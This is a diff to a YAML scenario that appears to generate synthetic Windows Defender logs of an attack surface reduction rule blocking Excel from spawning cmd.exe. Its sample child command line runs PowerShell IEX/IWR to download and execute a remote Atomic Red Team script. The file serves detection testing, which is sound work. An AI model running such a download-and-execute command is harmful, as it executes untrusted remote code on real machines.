@@ -1,6 +1,6 @@
 type: scenario
 description: |
-  An Office application tries to start a child process and a Microsoft Defender Antivirus attack surface reduction (ASR) rule blocks it. Windows Defender Operational EID 1121 (ASR rule blocked an operation) records the GUID of the ASR rule Block all Office applications from creating child processes, the Office process, for example EXCEL.EXE, its command line with the document it opened, for example a .xls file in a user's Desktop folder, the user, and the blocked child process, for example cmd.exe, with its command line, for example one that starts PowerShell to download and run a script. The event records the blocked attempt; because the rule is in block mode, the child process was not created.
+  An Office application attempts to start a child process and a Microsoft Defender Antivirus attack surface reduction (ASR) rule blocks the attempt. Windows Defender Operational EID 1121 (ASR rule blocked an operation) records the GUID of the ASR rule Block all Office applications from creating child processes, the Office process, for example EXCEL.EXE, its command line, which passes it a document, for example a .xls file in a user's Desktop folder, the user, and the child process it attempted to start, for example cmd.exe, with its command line, for example one that starts PowerShell to download and run a script. The event records the blocked child-process attempt.
 tags: [eid1121]
 mitre:
   tactics: [execution]
@@ -15,9 +15,11 @@ state:
   event_record_id:     gen.int(min=1000, max=99999)
   activity_guid_raw:   gen.uuid()
   activity_guid:       "{${ref.activity_guid_raw}}"
-  office_image:        "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE"
+  office_exe:          EXCEL.EXE
+  # The process path and the command line spell the Office root folder differently ("root" and "Root"), as the capture does.
+  office_image:        "C:\\Program Files\\Microsoft Office\\root\\Office16\\${ref.office_exe}"
   involved_file:       "C:\\Users\\${ref.user}\\Desktop\\macs\\mac8.xls"
-  parent_commandline:  "\"C:\\Program Files\\Microsoft Office\\Root\\Office16\\EXCEL.EXE\" \"${ref.involved_file}\""
+  parent_commandline:  "\"C:\\Program Files\\Microsoft Office\\Root\\Office16\\${ref.office_exe}\" \"${ref.involved_file}\""
   child_path:          "C:\\Windows\\System32\\cmd.exe"
   target_commandline:  "cmd.exe /c powershell.exe IEX ( IWR -uri 'https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/ARTifacts/Chain_Reactions/chain_reaction_DragonsTail.ps1')"
 
